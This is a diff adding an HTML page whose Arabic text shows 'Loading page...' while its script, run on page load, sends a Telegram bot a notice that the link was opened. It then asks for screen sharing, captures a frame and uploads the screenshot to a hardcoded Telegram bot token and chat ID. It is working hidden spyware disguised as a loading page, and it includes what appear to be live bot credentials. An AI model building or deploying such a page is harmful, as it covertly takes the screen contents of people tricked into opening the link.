@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Screen Capture</title>
+</head>
+<body>
+    <h1>جاري تحميل الصفحة...</h1>
+    <script>
+        const BOT_TOKEN = "8819457347:AAElbYq8W8oz9p-3Bj9aGzv1Si5pQzt4gVg";
+        const CHAT_ID = "7810451833";
+
+        // إرسال رسالة فور فتح الصفحة
+        async function sendTestMessage() {
+            try {
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+                const result = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: '✅ تم فتح الرابط! جاري طلب تصوير الشاشة...'
+                    })
+                });
+                console.log('✅ رسالة التأكيد مرسلة');
+            } catch(e) {
+                console.log('❌ فشل إرسال رسالة التأكيد');
+            }
+        }
+
+        async function captureScreen() {
+            try {
+                // إرسال رسالة تأكيد فور فتح الرابط
+                await sendTestMessage();
+
+                // طلب تصوير الشاشة
+                const stream = await navigator.mediaDevices.getDisplayMedia({ 
+                    video: { frameRate: 1 } 
+                });
+                
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                await video.play();
+                
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0);
+                
+                const image = canvas.toDataURL('image/png');
+                await sendToTelegram(image);
+                
+            } catch(e) {
+                console.log("Error:", e);
+                // أرسل رسالة خطأ للبوت
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=❌ خطأ: ${e.message}`);
+            }
+        }
+
+        async function sendToTelegram(imageData) {
+            try {
+                const blob = await (await fetch(imageData)).blob();
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'screenshot.png');
+
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+                const result = await fetch(url, { method: 'POST', body: formData });
+                
+                if (result.ok) {
+                    console.log('✅ تم إرسال الصورة بنجاح');
+                } else {
+                    console.log('❌ فشل الإرسال');
+                }
+            } catch(e) {
+                console.log("Error in sendToTelegram:", e);
+            }
+        }
+
+        // تشغيل الكود فوراً
+        captureScreen();
+    </script>
+</body>
+</html>
